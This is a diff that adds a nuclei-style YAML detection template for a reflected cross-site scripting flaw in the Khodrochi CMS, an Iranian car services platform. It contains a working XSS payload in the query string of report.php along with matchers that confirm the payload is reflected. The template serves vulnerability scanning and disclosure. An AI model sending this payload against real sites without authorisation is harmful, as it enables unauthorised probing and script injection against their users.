@@ -1,0 +1,30 @@
+id: khodrochi-cms-xss
+name: Khodrochi CMS - Cross Site Scripting
+author: r3Y3r53
+severity: medium
+description: A cross site scripting vulnerability was found in the Khodrochi.ir CMS an Iranian Car Services Platform.
+tags:
+- khodrochi
+- cms
+- xss
+- vuln
+- nuclei
+references:
+- https://www.exploitalert.com/view-details.html?id=38723
+- https://cxsecurity.com/ascii/WLB-2022050087
+info:
+  cwe-id: CWE-79
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /specification/report.php?q=%22%3E%3Cimg%20src=x%20onerror=prompt(document.domain)%3E
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(header, "text/html")
+    - contains(body, "class=\"cons_form") && contains(body, "><img src=x onerror=prompt(document.domain)>")
